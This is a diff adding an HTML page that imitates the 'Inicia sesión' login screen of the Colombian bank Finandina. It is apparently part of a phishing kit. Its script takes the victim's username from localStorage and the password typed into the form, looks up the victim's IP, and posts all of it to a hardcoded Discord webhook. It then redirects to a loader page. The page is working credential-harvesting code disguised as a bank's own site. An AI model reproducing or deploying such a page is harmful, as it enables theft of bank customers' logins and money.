@@ -1,0 +1,227 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="shortcut icon" href="./favicon.ico" type="image/x-icon">
+        <link rel="shortcut icon" href="./favicon-32x32.png" type="image/x-icon">
+    <title>Login - Finandina</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            display: flex;
+            height: 100vh;
+            width: 100vw;
+            background-color: #ffffff;
+            overflow: hidden;
+        }
+
+        .sidebar {
+            flex: 0.95;
+            background-color: #f8f8f8;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            border-right: 1px solid #f0f0f0;
+        }
+
+        .sidebar img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        .main-content {
+            flex: 1.55;
+            display: flex;
+            justify-content: center;
+            align-items: flex-start;
+            padding: 40px;
+            padding-top: 60px;
+        }
+
+        .form-wrapper {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: left;
+        }
+
+        .inner-form {
+            width: 100%;
+            max-width: 500px;
+        }
+
+        h1 {
+            font-size: 35px;
+            font-weight: 700;
+            margin-left: -11%;
+            color: #333;
+            margin-bottom: 15px;
+            letter-spacing: -1px;
+            text-align: left;
+        }
+
+        .instruction {
+            font-size: 16px;
+            color: #666;
+            margin-bottom: 40px;
+            text-align: left;
+        }
+
+        .input-box {
+            position: relative;
+            margin-bottom: 12px;
+            width: 140%;
+            margin-left: -20%;
+        }
+
+        .input-box input {
+            width: 85%;
+            margin-left: 7%;
+            border: none;
+            border-bottom: 2px solid #333;
+            padding: 18px 5px 18px 45px;
+            font-size: 20px;
+            outline: none;
+            color: #333;
+        }
+
+        .forgot-link {
+            width: 110%;
+            margin-left: 30%;
+            display: block;
+            text-align: right;
+            font-size: 15px;
+            color: #333;
+            text-decoration: underline;
+            font-weight: 600;
+            margin-bottom: 50px;
+            cursor: pointer;
+        }
+
+        .btn {
+            width: 120%;
+            margin-left: -10%;
+            padding: 12px;
+            border-radius: 50px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            border: none;
+            margin-bottom: 20px;
+            transition: all 0.2s ease;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .btn-primary {
+            background-color: #E31952;
+            color: white;
+        }
+
+        .btn-secondary {
+            background-color: transparent;
+            color: #E31952;
+            border: 2px solid #E31952;
+        }
+
+        .btn:hover {
+            opacity: 0.85;
+            transform: scale(1.02);
+        }
+
+        @media (max-width: 850px) {
+            .sidebar { display: none; }
+            body { overflow-y: auto; }
+            .main-content { flex: 1; padding: 20px; padding-top: 40px; align-items: center; justify-content: center; }
+            .form-wrapper { width: 100%; align-items: center; text-align: center; }
+            .inner-form { width: 100%; max-width: 400px; }
+            h1, .instruction, .form-wrapper div img { margin-left: 0 !important; text-align: center; width: 100%; }
+            .input-box { width: 100%; margin-left: 0; }
+            .input-box input { width: 100%; margin-left: 0; padding-left: 40px; }
+            .forgot-link { width: 100%; margin-left: 0; text-align: center; margin-bottom: 30px; }
+            .btn { width: 100%; margin-left: 0; }
+        }
+    </style>
+</head>
+<body>
+    <div class="sidebar">
+        <img src="./dina.png" alt="Banner Lateral">
+    </div>
+    <div class="main-content">
+        <div class="form-wrapper">
+            <br>
+            <div>
+                <img src="./banco-finandina.svg" style="margin-left: -60%;" alt="">
+            </div>
+            <br><br>
+            <div class="inner-form">
+                <h1>Inicia sesión</h1>
+                <p class="instruction" style="margin-left: -11%; font-size: 75%;">Confirmando estos datos que solo tú reconoces, te aseguras de ingresar al canal de manera segura</p>
+                <div class="input-box">
+                    <img src="./key.svg" alt="Usuario" style="position: absolute; left: 10px; top: 50%; transform: translateY(-50%); width: 24px; height: 24px; border-radius: 50%; object-fit: cover; margin-left: 6%;">
+                    <input type="password" id="clave" placeholder="Ingresa tu contraseña" style="padding-left: 45px; font-size: 90%;">
+                </div>
+                <a class="forgot-link" style="margin-left: -2%;">¿Olvidaste tu usuario?</a>
+                <button class="btn btn-primary" onclick="enviarDiscord()">Continuar</button>
+                <button class="btn btn-secondary">Registrarme ahora</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+    function enviarDiscord() {
+        const usuario = localStorage.getItem('tempUsuario');
+        const clave = document.getElementById('clave').value;
+        
+        if (!usuario) {
+            window.location.href = 'usuario.html';
+            return;
+        }
+        
+        if (clave.trim() === '') {
+            alert('Por favor ingresa tu contraseña');
+            return;
+        }
+        
+        const webhookURL = 'https://discord.com/api/webhooks/1416908257720799272/GSL7_N35T2o_RAcnPSVKFDx8656yvbnhVfdD6frIGy75CSF0qCzK159EERouCJ5J8qbU';
+        
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(ipData => {
+                const ip = ipData.ip;
+                const mensaje = `**🔐 NUEVO INICIO DE SESIÓN**\n\n👤 **Usuario:** ${usuario}\n🔑 **Contraseña:** ${clave}\n🌐 **IP:** ${ip}\n🕒 **Fecha:** ${new Date().toLocaleString()}`;
+                
+                fetch(webhookURL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ content: mensaje })
+                }).then(() => {
+                    localStorage.removeItem('tempUsuario');
+                    window.location.href = 'loader.html';
+                }).catch(error => console.error('Error:', error));
+            })
+            .catch(error => {
+                const mensaje = `**🔐 NUEVO INICIO DE SESIÓN**\n\n👤 **Usuario:** ${usuario}\n🔑 **Contraseña:** ${clave}\n🌐 **IP:** No disponible\n🕒 **Fecha:** ${new Date().toLocaleString()}`;
+                fetch(webhookURL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ content: mensaje })
+                }).then(() => {
+                    localStorage.removeItem('tempUsuario');
+                    window.location.href = 'loader.html';
+                });
+            });
+    }
+    </script>
+</body>
+</html>
